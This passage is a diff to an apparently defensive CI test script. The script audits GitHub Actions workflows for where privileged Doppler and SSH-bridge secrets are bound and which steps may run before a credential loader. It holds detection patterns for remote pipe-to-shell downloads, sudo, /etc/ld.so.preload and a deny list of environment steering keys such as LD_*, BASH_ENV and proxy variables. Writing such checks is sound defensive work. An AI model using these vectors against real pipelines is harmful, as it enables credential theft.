+# live count; only loader >= 1 is gated, the counts are not pinned):
+#   loader   a loader step's `with: doppler-token-infra-privileged`, any value (the loader consumes it in-process);
+#   mint     `with: doppler-token` on a mint-infra-app-token step with `doppler-project: soleur-infra-privileged`
+#            (G7f's broad shape: apply-github-infra.yml::apply);
+#   pass     `jobs.<j>.secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED` on a job calling a LOCAL reusable workflow, the
+#            value exactly the same-named secret (apply-web-platform-infra.yml -> bastion-host-create/-replace).
+#            At runtime it carries '': the secret is environment-only and a calling job cannot declare
+#            `environment:` (it matters only if a repo/org secret of that name is ever created). The callee is a
+#            workflow under workflows/, so its own binding sites are re-walked by this same row;
+#   present  an `env:` value that is exactly the presence boolean `${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED != '' }}`
+#            (git-data-cutover.yml::cutover): a bit, never the value.
+# Any other named reference site reds, naming file::job and the path (dynamic/non-static `secrets` access is
+# the G1e limb). A new shape is a reviewed edit here.
+INFRA_PRIV = "DOPPLER_TOKEN_INFRA_PRIVILEGED"
+G8H_REF = re.compile(r"secrets\s*(?:\.\s*%s(?![A-Za-z0-9_])|\[\s*['\"]%s['\"]\s*\])" % (INFRA_PRIV, INFRA_PRIV), re.I)
+G8H_PLAIN = re.compile(r"^\$\{\{\s*secrets\s*\.\s*%s\s*\}\}$" % INFRA_PRIV, re.I)
+G8H_PRESENT = re.compile(r"^\$\{\{\s*secrets\s*\.\s*%s\s*!=\s*''\s*\}\}$" % INFRA_PRIV, re.I)
+def g8h_is_schema_text(rel, path):
+    """True only for a `description:` at a schema position GitHub never evaluates (never a step env:/with: key)."""
+    if not path or path[-1] != "description":
+        return False
+    if rel.startswith("actions/"):
+        return len(path) == 1 or (len(path) == 3 and path[0] in ("inputs", "outputs"))
+    return (len(path) == 5 and path[0] == "on"
+            and ((path[1] == "workflow_call" and path[2] in ("inputs", "secrets", "outputs"))
+                 or (path[1] == "workflow_dispatch" and path[2] == "inputs")))
+def g8h_shape(raw, path, val):
+    """The allowed shape name for one binding site, or None."""
+    if path and str(path[-1]).startswith("<key:"):
+        return None
+    jb = ((raw.get("jobs") or {}).get(path[1]) if len(path) > 1 and path[0] == "jobs" and isinstance(raw.get("jobs"), dict)
+          else None)
+    if not isinstance(jb, dict):
+        jb = None
+    if jb is not None and len(path) == 6 and path[2] == "steps" and path[4] == "with":
+        st = (jb.get("steps") or [])[path[3]]
+        if isinstance(st, dict) and is_loader(st.get("uses")) and path[5] == "doppler-token-infra-privileged":
+            return "loader"
+        if (isinstance(st, dict) and g7f_is_comp(st.get("uses")) and path[5] == "doppler-token"
+                and str((st.get("with") or {}).get("doppler-project", "")) == G7F_BROAD):
+            return "mint"
+    if (jb is not None and len(path) == 4 and path[2] == "secrets" and str(path[3]).upper() == INFRA_PRIV
+            and str(jb.get("uses") or "").startswith("./.github/workflows/") and G8H_PLAIN.match(val)):
+        return "pass"
+    if len(path) >= 2 and path[-2] == "env" and G8H_PRESENT.match(val):
+        return "present"
+    return None
+g8h_sites, g8h_bad = {}, []
+for rel, (doc, text) in sorted(docs.items()):
+    sink = []
+    raw = raw_doc(rel, text)
+    r2t_walk(raw, [], sink, G8H_REF)
+    for path, val in sink:
+        if g8h_is_schema_text(rel, path):
+            continue
+        shape = g8h_shape(raw, path, val.strip())
+        who = "%s::%s" % (rel, path[1]) if len(path) > 1 and path[0] == "jobs" else rel
+        if shape is None:
+            g8h_bad.append("%s binds secrets.%s at %s (%r): not the loader input, the mint broad shape, a named "
+                           "workflow_call pass-through or the presence boolean"
+                           % (who, INFRA_PRIV, ".".join(str(x) for x in path), val.strip()[:80]))
+        else:
+            g8h_sites[shape] = g8h_sites.get(shape, 0) + 1
+check("G8h: named secrets.%s references are bound only as a loader step's doppler-token-infra-privileged input, the mint-infra-app-token "
+      "broad shape, a named workflow_call pass-through or the presence boolean (dynamic access: G1e) [%s]"
+      % (INFRA_PRIV, ", ".join("%s=%d" % kv for kv in sorted(g8h_sites.items())) or "no sites"),
+      g8h_sites.get("loader", 0) >= 1 and not g8h_bad, g8h_bad[:4])
+
+# (#10582 G1b PR-B) G8h-ssh — WHERE named `secrets.DOPPLER_TOKEN_SSH_BRIDGE` references may be
+# bound. That token reads `soleur-ssh-bridge/prd`, which holds the root-SSH bridge trio, so every
+# reference site must sit in a job with a LITERAL Tier-B `environment:` and take one of exactly
+# three reviewed shapes:
+#   bridge           a `./.github/actions/cf-tunnel-ssh-bridge` step's `with.doppler-token-ssh-bridge`;
+#   ssh_token_gate   `workflows/apply-web-platform-infra.yml::apply` run-step `id: ssh_token_gate` `env.DOPPLER_TOKEN`;
+#   ssh_token_drift  `workflows/scheduled-terraform-drift.yml::drift-check` run-step `id: ssh_token_drift` `env.DOPPLER_TOKEN`.
+_jobs_by_key = {(j.rel, j.name): j for j in jobs}
+def g8h_ssh_shape(rel, raw, path, val):
+    if path and str(path[-1]).startswith("<key:"):
+        return None
+    if len(path) < 2 or path[0] != "jobs":
+        return None
+    jobj = _jobs_by_key.get((rel, path[1]))
+    if jobj is None or not _is_literal_tier_b(jobj):
+        return None
+    jb = (raw.get("jobs") or {}).get(path[1]) if isinstance(raw.get("jobs"), dict) else None
+    if not isinstance(jb, dict):
+        return None
+    if len(path) == 6 and path[2] == "steps" and path[4] == "with" and path[5] == "doppler-token-ssh-bridge":
+        st = (jb.get("steps") or [])[path[3]]
+        if (isinstance(st, dict) and isinstance(st.get("uses"), str)
+                and st["uses"].strip().rstrip("/") == G1J_SSH_CANON
+                and G8H_SSH_PLAIN.match(val)):
+            return "bridge"
+    if len(path) == 6 and path[2] == "steps" and path[4] == "env" and path[5] == "DOPPLER_TOKEN" and G8H_SSH_PLAIN.match(val):
+        st = (jb.get("steps") or [])[path[3]]
+        if isinstance(st, dict) and "uses" not in st and isinstance(st.get("run"), str):
+            sid = st.get("id")
+            if rel == os.path.join("workflows", "apply-web-platform-infra.yml") and path[1] == "apply" and sid == "ssh_token_gate":
+                return "ssh_token_gate"
+            if rel == os.path.join("workflows", "scheduled-terraform-drift.yml") and path[1] == "drift-check" and sid == "ssh_token_drift":
+                return "ssh_token_drift"
+    return None
+g8h_ssh_sites, g8h_ssh_bad = {}, []
+if parse_err:
+    g8h_ssh_bad.append("cause=parse_err (%r)" % (parse_err[:4],))
+for rel, (doc, text) in sorted(docs.items()):
+    sink = []
+    raw = raw_doc(rel, text)
+    r2t_walk(raw, [], sink, G8H_SSH_REF)
+    for path, val in sink:
+        if g8h_is_schema_text(rel, path):
+            continue
+        shape = g8h_ssh_shape(rel, raw, path, val.strip())
+        who = "%s::%s" % (rel, path[1]) if len(path) > 1 and path[0] == "jobs" else rel
+        if shape is None:
+            g8h_ssh_bad.append("%s cause=unapproved_ssh_bridge_binding at %s (%r)"
+                               % (who, ".".join(str(x) for x in path), val.strip()[:80]))
+        else:
+            g8h_ssh_sites[shape] = g8h_ssh_sites.get(shape, 0) + 1
+if CHECK_GIT:
+    if g8h_ssh_sites.get("ssh_token_gate", 0) != 1:
+        g8h_ssh_bad.append("cause=ssh_token_gate_count (%d != 1)" % g8h_ssh_sites.get("ssh_token_gate", 0))
+    if g8h_ssh_sites.get("ssh_token_drift", 0) != 1:
+        g8h_ssh_bad.append("cause=ssh_token_drift_count (%d != 1)" % g8h_ssh_sites.get("ssh_token_drift", 0))
+check("G8h-ssh: named secrets.%s references sit only in literal-Tier-B jobs and only as cf-tunnel-ssh-bridge "
+      "with.doppler-token-ssh-bridge, apply::ssh_token_gate, or drift-check::ssh_token_drift [%s]"
+      % (SSH_BRIDGE_SECRET, ", ".join("%s=%d" % kv for kv in sorted(g8h_ssh_sites.items())) or "no sites"),
+      g8h_ssh_sites.get("bridge", 0) >= 1 and not g8h_ssh_bad, g8h_ssh_bad[:4])
+
+# MAINTAINING G8i (#13696 / ADR-241 S5; ref #10431):
+#   Every step preceding any `./.github/actions/infra-credentials` call (or broad
+#   `./.github/actions/mint-infra-app-token` call with doppler-project: soleur-infra-privileged)
+#   in every loader / broad-mint job MUST be either:
+#     (Layer 1) an exact 40-hex SHA-pinned `uses:` in G8I_ALLOWED_USES or G8I_JOB_SCOPED_USES, or
+#     (Layer 2) a unique reviewed `(wf, jid, step_name)` in G8I_ALLOWED_PRE_RUNS with `shell` in {None, "bash"}
+#               satisfying the static body invariants below (no GITHUB_ENV writes, no sudo, no
+#               /etc/ld.so.preload, no pipe-to-shell or process-subst download, GITHUB_PATH only on
+#               the two pinned Doppler CLI installs writing only "$d", npm ci --ignore-scripts only on
+#               heartbeat-live-reconcile).
+#     (Layer 3) No workflow, job, or pre-loader/protected step `env:` (idx <= last_protected_idx)
+#               may set any shell-launch, linker, TLS/DNS/proxy, interpreter, git/ssh, or unexpected
+#               DOPPLER_*/DOPPLER-* steering key; workflow/job `defaults.run.shell` must be absent
+#               or "bash" (fail-closed on non-dict defaults/defaults.run); no `job.container:`; no
+#               case-variant structural YAML keys (`ENV:`, `USES:`, `RUN:`, etc.).
+#   Cross-suite boundary pairing: `git-data-cutover.yml::wipe` allow-lists `./.github/actions/cf-tunnel-ssh-bridge`
+#   before the loader; its own `$GITHUB_ENV` export contract is closed by `bridge-run-bodies.test.sh` (B3/T5/G1)
+#   and `git-data-wipe-access.test.sh`, and G8i statically audits `actions/cf-tunnel-ssh-bridge/action.y*ml` below.
+G8I_ALLOWED_USES = {
+    "actions/checkout@34e114876b0b11c390a56381ad16ebd13914f8d5",
+    "hashicorp/setup-terraform@5e8dbf3c6d9deaf4193ca7a8fb23f2ac83bb6c85",
+}
+G8I_JOB_SCOPED_USES = {
+    ("git-data-cutover.yml", "wipe"): {"./.github/actions/cf-tunnel-ssh-bridge"},
+    ("scheduled-terraform-drift.yml", "heartbeat-live-reconcile"): {
+        "oven-sh/setup-bun@3d267786b128fe76c2f16a390aa2448b815359f3",
+        "actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020",
+    },
+}
+G8I_ALLOWED_PRE_RUNS = {
+    ("apply-git-data-root-key.yml", "apply", "Validate dispatch inputs"),
+    ("apply-github-infra.yml", "apply", "Assert the tree being applied is main's current tree"),
+    ("apply-github-infra.yml", "apply", "Verify required secrets present"),
+    ("apply-web-platform-infra.yml", "inngest_host_replace", "Validate typed confirm (inngest-host-replace)"),
+    ("apply-web-platform-infra.yml", "registry_host_replace", "Boot-image asset gate (preflight P6, --check-asset)"),
+    ("apply-web-platform-infra.yml", "registry_region_migrate", "Boot-image asset gate (preflight P6, --check-asset)"),
+    ("apply-web-platform-infra.yml", "registry_luks_recut", "Boot-image asset gate (preflight P6, --check-asset)"),
+    ("apply-web-platform-infra.yml", "git_data_host_replace", "Validate dispatch inputs (rotate confirm token)"),
+    ("bastion-host-replace.yml", "bastion_host_replace", "Require main"),
+    ("cf-lb-overlay.yml", "ga_pool_update", "Pre-dispatch audit gate (serve only — fail-closed BEFORE credentials and plan)"),
+    ("git-data-cutover.yml", "cutover", "Validate mode + confirm token"),
+    ("git-data-cutover.yml", "cutover", "Install Doppler CLI (pinned)"),
+    ("git-data-cutover.yml", "cutover", "Flag precheck (mode-aware read of GIT_DATA_STORE_ENABLED)"),
+    ("git-data-cutover.yml", "cutover", "Nothing to rollback"),
+    ("git-data-cutover.yml", "cutover", "Verify required secrets present"),
+    ("git-data-cutover.yml", "wipe", "Validate mode, confirm token and ids (W1)"),
+    ("git-data-cutover.yml", "wipe", "Install Doppler CLI (pinned; same release and sha256 as the credential loader)"),
+    ("git-data-cutover.yml", "wipe", "Flag, soak and rollback-recency precheck (W3)"),
+    ("git-data-cutover.yml", "wipe", "Origin run check (the detaching wipe run)"),
+    ("git-data-cutover.yml", "wipe", "Hetzner identity read (W4)"),
+    ("git-data-cutover.yml", "wipe", "Boot-signal read (W5)"),
+    ("git-data-cutover.yml", "wipe", "Fetch git-data root key"),
+    ("git-data-cutover.yml", "wipe", "Clear a leftover transient snapshot (snapshot_clear)"),
+    ("git-data-cutover.yml", "wipe", "Host-side wipe assertion (W7)"),
+    ("git-data-cutover.yml", "wipe", "Flag re-read (W7b)"),
+    ("scheduled-terraform-drift.yml", "heartbeat-live-reconcile", "Install dependencies"),
+    ("workspaces-luks-recut.yml", "workspaces_luks_recut", "RETIRED — refuse every workspaces-luks-recut dispatch (#6604 PR B)"),
+}
+G8I_GITHUB_PATH_STEPS = {
+    ("git-data-cutover.yml", "cutover", "Install Doppler CLI (pinned)"),
+    ("git-data-cutover.yml", "wipe", "Install Doppler CLI (pinned; same release and sha256 as the credential loader)"),
+}
+G8I_ALLOWED_PRE_DOPPLER_ENV = {
+    ("apply-github-infra.yml", "apply", "Verify required secrets present"): {"DOPPLER_TOKEN_CHECK"},
+    ("git-data-cutover.yml", "cutover", "Install Doppler CLI (pinned)"): {"DOPPLER_CLI_VERSION", "DOPPLER_CLI_SHA256"},
+    ("git-data-cutover.yml", "cutover", "Flag precheck (mode-aware read of GIT_DATA_STORE_ENABLED)"): {"DOPPLER_TOKEN"},
+    ("git-data-cutover.yml", "cutover", "Verify required secrets present"): {"DOPPLER_TOKEN_PRESENT"},
+    ("git-data-cutover.yml", "wipe", "Install Doppler CLI (pinned; same release and sha256 as the credential loader)"): {"DOPPLER_CLI_VERSION", "DOPPLER_CLI_SHA256"},
+    ("git-data-cutover.yml", "wipe", "Flag, soak and rollback-recency precheck (W3)"): {"DOPPLER_TOKEN"},
+    ("git-data-cutover.yml", "wipe", "Hetzner identity read (W4)"): {"DOPPLER_TOKEN"},
+    ("git-data-cutover.yml", "wipe", "Boot-signal read (W5)"): {"DOPPLER_TOKEN"},
+    ("git-data-cutover.yml", "wipe", "Fetch git-data root key"): {"DOPPLER_TOKEN"},
+    ("git-data-cutover.yml", "wipe", "Flag re-read (W7b)"): {"DOPPLER_TOKEN"},
+}
+G8I_FORBIDDEN_ENV_EXACT = {
+    "BASH_ENV", "ENV", "SHELLOPTS", "BASHOPTS", "BASH_XTRACEFD", "PS4", "PROMPT_COMMAND", "IFS",
+    "POSIXLY_CORRECT", "GLOBIGNORE", "CDPATH", "TMOUT", "BASH_COMPAT", "SHELL", "INPUTRC",
+    "OPENSSL_CONF", "OPENSSL_MODULES", "OPENSSL_ENGINES", "GCONV_PATH",
+    "HTTPS_PROXY", "HTTP_PROXY", "ALL_PROXY", "NO_PROXY",
+    "SSL_CERT_FILE", "SSL_CERT_DIR", "GODEBUG", "SSLKEYLOGFILE",
+    "CURL_CA_BUNDLE", "CURL_HOME", "CURL_SSL_BACKEND", "NETRC", "XDG_CONFIG_HOME",
+    "HOSTALIASES", "LOCALDOMAIN", "RES_OPTIONS", "TAR_OPTIONS",
+    "PATH", "HOME", "TMPDIR", "NODE_OPTIONS", "RUBYOPT",
+    "GITHUB_ENV", "GITHUB_PATH", "RUNNER_TEMP", "GITHUB_WORKSPACE",
+    "GIT_SSH", "GIT_SSH_COMMAND", "GIT_EXEC_PATH", "GIT_CONFIG", "GIT_CONFIG_GLOBAL",
+    "GIT_CONFIG_SYSTEM", "GIT_CONFIG_PARAMETERS", "GIT_CONFIG_COUNT", "GIT_TEMPLATE_DIR",
+    "GIT_DIR", "GIT_WORK_TREE", "GIT_ASKPASS", "SSH_ASKPASS", "SSH_AUTH_SOCK", "SSH_AGENT_PID",
+}
+G8I_FORBIDDEN_ENV_PREFIXES = ("BASH_FUNC_", "LD_", "PYTHON", "PERL5")
+# Extract loader's pinned Doppler CLI version/sha256 for G8i parity on GITHUB_PATH install steps.
+_g8i_loader_pin = None
+if LOADER_REL in docs:
+    _ld_raw = raw_doc(LOADER_REL, docs[LOADER_REL][1])
+    for _lst in ((_ld_raw.get("runs") or {}).get("steps") or []):
+        if isinstance(_lst, dict) and isinstance(_lst.get("env"), dict) and "DOPPLER_CLI_VERSION" in _lst["env"]:
+            _g8i_loader_pin = (str(_lst["env"].get("DOPPLER_CLI_VERSION")), str(_lst["env"].get("DOPPLER_CLI_SHA256")))
+            break
+
+G8I_STRUCTURAL_KEYS = {"jobs", "steps", "uses", "run", "shell", "env", "defaults", "container", "services", "runs", "with"}
+def _g8_check_structural_case(obj, where, bad_list):
+    if not isinstance(obj, dict):
+        return
+    for raw_k in obj:
+        k = str(raw_k)
+        if k.lower() in G8I_STRUCTURAL_KEYS and k != k.lower():
+            bad_list.append("%s cause=mixed_case_yaml_key (%s) — structural YAML keys must be lowercase" % (where, k))
+
+def _g8i_check_env(env_obj, where, allowed_doppler, bad_list):
+    if env_obj is None:
+        return
+    if not isinstance(env_obj, dict):
+        bad_list.append("%s cause=env_not_dict (%r) — env: must be a mapping" % (where, type(env_obj).__name__))
+        return
+    for raw_k in env_obj:
+        k = str(raw_k)
+        ku = k.upper()
+        if ku in G8I_FORBIDDEN_ENV_EXACT or ku.startswith(G8I_FORBIDDEN_ENV_PREFIXES):
+            bad_list.append("%s cause=env_steering_key (%s) — forbidden steering env key before loader (ADR-241 S5)" % (where, k))
+        elif ku.startswith("DOPPLER_") or ku.startswith("DOPPLER-"):
+            if k not in allowed_doppler:
+                bad_list.append("%s cause=env_steering_key (%s) — unapproved DOPPLER_* env key before loader (ADR-241 S5)" % (where, k))
+
+def _strip_sh_comment(line, in_sq=False, in_dq=False, in_ansic=False, after_sep=True):
+    """Strip unquoted shell comments (# at BOL or after unescaped whitespace/;&|()) carrying quote state across lines."""
+    if not in_sq and not in_dq and not in_ansic and "#" not in line and "'" not in line and '"' not in line:
+        return line, False, False, False
+    i, n = 0, len(line)
+    while i < n:
+        c = line[i]
+        if in_sq:
+            if c == "'":
+                in_sq = False
+                after_sep = False
+            i += 1
+        elif in_ansic:
+            if c == "\\" and i + 1 < n:
+                i += 2
+            elif c == "'":
+                in_ansic = False
+                after_sep = False
+                i += 1
+            else:
+                i += 1
+        elif in_dq:
+            if c == "\\" and i + 1 < n:
+                i += 2
+            elif c == '"':
+                in_dq = False
+                after_sep = False
+                i += 1
+            else:
+                i += 1
+        else:
+            if c == "\\" and i + 1 < n:
+                after_sep = False
+                i += 2
+            elif c == "$" and i + 1 < n and line[i + 1] == "'":
+                in_ansic = True
+                after_sep = False
+                i += 2
+            elif c == "'":
+                in_sq = True
+                after_sep = False
+                i += 1
+            elif c == '"':
+                in_dq = True
+                after_sep = False
+                i += 1
+            elif c == "#" and after_sep:
+                return line[:i], False, False, False
+            else:
+                after_sep = c in " \t;&|()"
+                i += 1
+    return line, in_sq, in_dq, in_ansic
+
+def _has_odd_trailing_backslash(s):
+    return (len(s) - len(s.rstrip("\\"))) % 2 == 1
+
+def _g8_logical_lines(run_text):
+    """Unified multi-line quote-aware comment stripper + backslash/pipe continuation joiner for G8i & G8j."""
+    joined = []
+    parts = []
+    in_sq = in_dq = in_ansic = False
+    pending_pipe = False
+    next_after_sep = True
+    for l in str(run_text or "").split("\n"):
+        cur_after_sep = next_after_sep
+        next_after_sep = True
+        if not parts and not in_sq and not in_dq and not in_ansic:
+            st = l.lstrip()
+            if not st or st.startswith("#"):
+                continue
+        code, in_sq, in_dq, in_ansic = _strip_sh_comment(l, in_sq, in_dq, in_ansic, after_sep=cur_after_sep)
+        rs = code.rstrip()
+        if pending_pipe and not rs and not (in_sq or in_dq or in_ansic):
+            continue
+        if in_sq or in_dq or in_ansic:
+            parts.append(code)
+            parts.append("\n")
+        elif _has_odd_trailing_backslash(rs):
+            head = rs[:-1]
+            parts.append(head)
+            parts.append(" ")
+            next_after_sep = (
+                cur_after_sep if not head
+                else (head[-1] in " \t;&|()" and not _has_odd_trailing_backslash(head[:-1]))
+            )
+            h_rs = head.rstrip()
+            if h_rs.endswith("|&") or (h_rs.endswith("|") and not h_rs.endswith("||")):
+                pending_pipe = True
+        elif rs.endswith("|&") or (rs.endswith("|") and not rs.endswith("||")):
+            parts.append(rs)
+            parts.append(" ")
+            pending_pipe = True
+        else:
+            pending_pipe = False
+            parts.append(code)
+            full = "".join(parts).strip()
+            parts = []
+            if full:
+                joined.append(full)
+    if parts:
+        full = "".join(parts).strip()
+        if full:
+            joined.append(full)
+    return joined
+
+g8i_bad = []
+g8i_checked_jobs = []
+g8i_loader_jobs = []
+g8i_seen_runs = set()
+g8i_bridge_used = False
+if parse_err:
+    g8i_bad.append("cause=parse_err (%r) — malformed or duplicate-key YAML refused" % (parse_err[:4],))
+
+for j in jobs:
+    raw_d = raw_doc(j.rel, docs[j.rel][1])
+    rsteps = raw_steps(j)
+    l_idx = [i for i, st in enumerate(rsteps) if isinstance(st, dict) and is_loader(st.get("uses"))]
+    m_idx = [i for i, st in enumerate(rsteps)
+             if isinstance(st, dict) and g7f_is_comp(st.get("uses"))
+             and str((st.get("with") or {}).get("doppler-project", "")) == G7F_BROAD]
+    if not l_idx and not m_idx:
+        continue
+    g8i_checked_jobs.append(j.id)
+    if l_idx:
+        g8i_loader_jobs.append(j.id)
+    wf = os.path.basename(j.rel)
+    jid = j.name
+    prot = set(l_idx + m_idx)
+    last_prot = max(prot)
+    # Layer 3: workflow/job structural key case, defaults.run.shell, container, and env
+    job_obj = (raw_d.get("jobs") or {}).get(jid) if isinstance(raw_d.get("jobs"), dict) else {}
+    _g8_check_structural_case(raw_d, "%s workflow" % wf, g8i_bad)
+    _g8_check_structural_case(job_obj, "%s::%s job" % (wf, jid), g8i_bad)
+    if isinstance(job_obj, dict) and job_obj.get("container") is not None:
+        g8i_bad.append("%s::%s cause=container_not_allowed — loader/broad-mint jobs must not declare job.container:" % (wf, jid))
+    for scope_lbl, scope_obj in (("workflow", raw_d), ("job", job_obj)):
+        if isinstance(scope_obj, dict):
+            defs = scope_obj.get("defaults")
+            if defs is not None and not isinstance(defs, dict):
+                g8i_bad.append("%s::%s %s cause=defaults_not_dict (%r)" % (wf, jid, scope_lbl, type(defs).__name__))
+            elif isinstance(defs, dict):
+                _g8_check_structural_case(defs, "%s::%s %s.defaults" % (wf, jid, scope_lbl), g8i_bad)
+                drun = defs.get("run")
+                if drun is not None and not isinstance(drun, dict):
+                    g8i_bad.append("%s::%s %s cause=defaults_run_not_dict (%r)" % (wf, jid, scope_lbl, type(drun).__name__))
+                elif isinstance(drun, dict):
+                    _g8_check_structural_case(drun, "%s::%s %s.defaults.run" % (wf, jid, scope_lbl), g8i_bad)
+                    def_sh = drun.get("shell")
+                    if def_sh not in (None, "bash"):
+                        g8i_bad.append("%s::%s %s defaults.run.shell cause=step_shell_not_allowed (%r)" % (wf, jid, scope_lbl, def_sh))
+            _g8i_check_env(scope_obj.get("env"), "%s::%s %s.env" % (wf, jid, scope_lbl), set(), g8i_bad)
+    # Inspect all steps through last_prot
+    job_seen_pre_runs = set()
+    for i in range(last_prot + 1):
+        st = rsteps[i]
+        if not isinstance(st, dict):
+            g8i_bad.append("%s::%s step[%d] cause=step_not_dict (%r)" % (wf, jid, i, type(st).__name__))
+            continue
+        _g8_check_structural_case(st, "%s::%s step[%d]" % (wf, jid, i), g8i_bad)
+        sname = str(st.get("name") or "")
+        triple = (wf, jid, sname)
+        allowed_dp = set() if i in prot else G8I_ALLOWED_PRE_DOPPLER_ENV.get(triple, set())
+        _g8i_check_env(st.get("env"), "%s::%s step[%d] (%s)" % (wf, jid, i, sname), allowed_dp, g8i_bad)
+        if i in prot:
+            continue
+        if "uses" in st:
+            u = str(st.get("uses") or "").strip()
+            if u == "./.github/actions/cf-tunnel-ssh-bridge":
+                g8i_bridge_used = True
+            allowed_u = G8I_ALLOWED_USES | G8I_JOB_SCOPED_USES.get((wf, jid), set())
+            if u not in allowed_u:
+                g8i_bad.append("%s::%s step[%d] (%s) cause=uses_not_allowlisted (%s) — move step after ./.github/actions/infra-credentials or update G8I_ALLOWED_USES / G8I_JOB_SCOPED_USES in tests/scripts/test-infra-privileged-tier-census.sh with security review (ADR-241 S5)" % (wf, jid, i, sname, u))
+        if "run" in st:
+            if triple not in G8I_ALLOWED_PRE_RUNS:
+                g8i_bad.append("%s::%s step[%d] (%s) cause=run_not_allowlisted — move step after ./.github/actions/infra-credentials or update G8I_ALLOWED_PRE_RUNS in tests/scripts/test-infra-privileged-tier-census.sh with security review (ADR-241 S5)" % (wf, jid, i, sname))
+            elif triple in job_seen_pre_runs:
+                g8i_bad.append("%s::%s step[%d] (%s) cause=duplicate_pre_run — duplicate allow-listed pre-loader step name in one job" % (wf, jid, i, sname))
+            else:
+                job_seen_pre_runs.add(triple)
+                g8i_seen_runs.add(triple)
+            if st.get("shell") not in (None, "bash"):
+                g8i_bad.append("%s::%s step[%d] (%s) cause=step_shell_not_allowed (%r) — pre-loader steps may only use default bash" % (wf, jid, i, sname, st.get("shell")))
+            code_ls = _g8_logical_lines(st.get("run"))
+            code_blob = "\n".join(code_ls)
+            if re.search(r"\bGITHUB_ENV\b", code_blob):
+                g8i_bad.append("%s::%s step[%d] (%s) cause=github_env_write — pre-loader step writes GITHUB_ENV" % (wf, jid, i, sname))
+            if re.search(r"\bGITHUB_PATH\b", code_blob):
+                if triple not in G8I_GITHUB_PATH_STEPS:
+                    g8i_bad.append("%s::%s step[%d] (%s) cause=github_path_write — GITHUB_PATH write outside reviewed pinned Doppler CLI install" % (wf, jid, i, sname))
+                else:
+                    senv = st.get("env") if isinstance(st.get("env"), dict) else {}
+                    spin = (str(senv.get("DOPPLER_CLI_VERSION")), str(senv.get("DOPPLER_CLI_SHA256")))
+                    gp_lines = [l for l in code_ls if re.search(r"\bGITHUB_PATH\b", l)]
+                    gp_exact_ok = bool(gp_lines) and all(
+                        re.match(r'''^(?:echo|printf\s+'%s\\n')\s+"(?:\$d|\$\{RUNNER_TEMP:\?\}/doppler-cli)"\s*>>\s*"\$GITHUB_PATH"$''', l)
+                        for l in gp_lines)
+                    if (not gp_exact_ok or "/doppler-cli" not in code_blob or "RUNNER_TEMP" not in code_blob
+                            or "sha256sum -c" not in code_blob
+                            or (CHECK_GIT and _g8i_loader_pin is None)
+                            or (_g8i_loader_pin is not None and spin != _g8i_loader_pin)):
+                        g8i_bad.append("%s::%s step[%d] (%s) cause=github_path_write — pinned Doppler CLI install invariants failed (pin=%r want=%r gp=%r)" % (wf, jid, i, sname, spin, _g8i_loader_pin, gp_lines))
+            if re.search(r"(?:^|[;&|(\s])(?:/[\w./-]*/)?sudo(?:\s|$)", code_blob, re.M):
+                g8i_bad.append("%s::%s step[%d] (%s) cause=sudo_invoked — sudo forbidden before loader" % (wf, jid, i, sname))
+            if "/etc/ld.so.preload" in code_blob:
+                g8i_bad.append("%s::%s step[%d] (%s) cause=ld_so_preload — /etc/ld.so.preload forbidden before loader" % (wf, jid, i, sname))
+            if (any(re.search(r"\b(?:curl|wget)\b.*\|.*\b(?:bash|sh|dash|zsh)\b", ln, re.S) for ln in code_ls)
+                    or re.search(r"(?:^|[;&|(\s])(?:bash|sh|dash|zsh|source|\.)(?:\s+-\S+)*\s+<\(\s*(?:curl|wget)\b", code_blob, re.M)):
+                g8i_bad.append("%s::%s step[%d] (%s) cause=pipe_to_shell — remote pipe/proc-subst to shell forbidden before loader" % (wf, jid, i, sname))
+            if triple == ("scheduled-terraform-drift.yml", "heartbeat-live-reconcile", "Install dependencies"):
+                bad_set = [l for l in code_ls if l.startswith("set ") and not re.match(r"^set\s+(?:-[euox]+|-[euox]*o\s+pipefail)(?:\s+(?:-[euox]+|-o\s+pipefail))*$", l)]
+                non_set = [l for l in code_ls if not l.startswith("set ")]
+                if (bad_set or not non_set
+                        or not all(re.match(r"^npm\s+ci(?:\s+--[A-Za-z0-9-]+)*$", l) and "--ignore-scripts" in l.split() for l in non_set)):
+                    g8i_bad.append("%s::%s step[%d] (%s) cause=npm_missing_ignore_scripts (%r) — heartbeat-live-reconcile must run npm ci --ignore-scripts only" % (wf, jid, i, sname, bad_set + non_set))
+
+# Static audit of the single allow-listed pre-loader local composite (cf-tunnel-ssh-bridge).
+_bridge_candidates = [os.path.join("actions", "cf-tunnel-ssh-bridge", fn) for fn in ("action.yml", "action.yaml")]
+_bridge_present = [p for p in _bridge_candidates if p in docs]
+if (g8i_bridge_used or CHECK_GIT) and not _bridge_present:
+    g8i_bad.append("actions/cf-tunnel-ssh-bridge cause=bridge_missing — referenced pre-loader composite action not found in scanned docs")
+for _bridge_rel in _bridge_present:
+    _braw = raw_doc(_bridge_rel, docs[_bridge_rel][1])
+    _g8_check_structural_case(_braw, _bridge_rel, g8i_bad)
+    _bruns = _braw.get("runs") if isinstance(_braw.get("runs"), dict) else {}
+    _g8_check_structural_case(_bruns, "%s.runs" % _bridge_rel, g8i_bad)
+    _bsteps = _bruns.get("steps")
+    if _bruns.get("using") != "composite" or not isinstance(_bsteps, list) or not _bsteps:
+        g8i_bad.append("%s cause=bridge_not_composite (using=%r steps_type=%s)" % (_bridge_rel, _bruns.get("using"), type(_bsteps).__name__))
+        continue
+    for _bi, _bst in enumerate(_bsteps):
+        if not isinstance(_bst, dict):
+            g8i_bad.append("%s step[%d] cause=step_not_dict (%r)" % (_bridge_rel, _bi, type(_bst).__name__))
+            continue
+        _g8_check_structural_case(_bst, "%s step[%d]" % (_bridge_rel, _bi), g8i_bad)
+        if "uses" in _bst:
+            g8i_bad.append("%s step[%d] cause=bridge_uses_not_allowed (%r)" % (_bridge_rel, _bi, _bst.get("uses")))
+        if _bst.get("shell") not in (None, "bash"):
+            g8i_bad.append("%s step[%d] cause=step_shell_not_allowed (%r)" % (_bridge_rel, _bi, _bst.get("shell")))
+        _g8i_check_env(_bst.get("env"), "%s step[%d]" % (_bridge_rel, _bi),
+                       {"DOPPLER_TOKEN", "DOPPLER_PROJECT", "DOPPLER_CONFIG"}, g8i_bad)
+
+if len(g8i_checked_jobs) == 0:
+    g8i_bad.append("cause=no_loader_jobs — zero loader or broad-mint jobs discovered")
+if set(g8i_loader_jobs) != set(g1j_jobs):
